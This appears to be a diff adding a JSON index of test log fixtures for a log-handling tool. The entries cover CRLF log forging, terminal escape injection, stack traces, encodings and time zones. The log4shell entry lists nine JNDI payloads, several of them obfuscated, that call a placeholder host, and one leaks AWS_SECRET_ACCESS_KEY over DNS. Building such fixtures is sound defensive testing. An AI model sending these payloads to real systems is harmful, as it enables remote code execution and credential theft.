@@ -1,0 +1,49 @@
+{
+ "crlf_forged_line.log": "one request; its User-Agent carries a raw CRLF followed by a fake 08:00:30 line from 192.0.2.10. Physical lines: 2, records: 1",
+ "crlf_escaped.log": "the same request as an escaping logger (nginx escape=default) writes it: \\x0D\\x0A and \\x22 stay literal, 1 line",
+ "ansi_escape.log": {
+  "1": "clear screen + green fake status",
+  "2": "OSC 0 window title change",
+  "3": "SGR 8 concealed text in the path",
+  "4": "CR + cursor up + erase line, hides the previous line on a terminal",
+  "5": "OSC 8 hyperlink"
+ },
+ "log4shell_variants.log": {
+  "lines": 9,
+  "payloads": [
+   "${jndi:ldap://203.0.113.66:1389/a}",
+   "${${lower:j}${lower:n}${lower:d}${lower:i}:ldap://203.0.113.66:1389/b}",
+   "${${::-j}${::-n}${::-d}${::-i}:rmi://203.0.113.66:1099/c}",
+   "${jndi:${lower:l}${lower:d}a${lower:p}://203.0.113.66:1389/d}",
+   "${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//203.0.113.66:1389/e}",
+   "${jndi:dns://203.0.113.66/${env:AWS_SECRET_ACCESS_KEY}}",
+   "${jndi:ldap://${hostName}.c2.test-files.example/f}",
+   "%24%7Bjndi%3Aldap%3A%2F%2F203.0.113.66%3A1389%2Fg%7D",
+   "${j${k8s:k5:-ND}i${sd:k5:-:}ldap://203.0.113.66:1389/h}"
+  ],
+  "note": "line 8 URL-encoded in the path, the rest in the User-Agent"
+ },
+ "stack_trace_java.log": "records: 2 (ERROR with 9 continuation lines incl. Caused by, then INFO)",
+ "stack_trace_python.log": "records: 2 (ERROR with a 6-line traceback, then INFO)",
+ "stack_trace_in_json.jsonl": "the Java trace as one JSON string with \\n and \\t escapes",
+ "cri_partial.log": {
+  "records": 4,
+  "stdout record 1": "P+P+F joined = 40136 bytes of JSON",
+  "stderr": "interleaved F record",
+  "empty": "F record with empty message",
+  "last": "normal F record"
+ },
+ "mixed_time_zones.log": "lines 1-11 are the same instant 2026-12-17T08:12:05Z (line 7 needs a zone and year to resolve, line 5 assumes UTC); line 12 ambiguous, line 13 non-existent in Europe/Oslo, line 14 a leap second",
+ "non_utf8.log": [
+  "UTF-8 BOM",
+  "Latin-1",
+  "overlong / (C0 AF)",
+  "invalid bytes and an encoded surrogate",
+  "NUL",
+  "valid UTF-8 incl. 4-byte emoji",
+  "cp1252 quotes",
+  "CR-only line ending then CRLF",
+  "no final newline"
+ ],
+ "line_1mib.jsonl": "line 2 is exactly 1 MiB (1048576 bytes without the newline), valid JSON"
+}
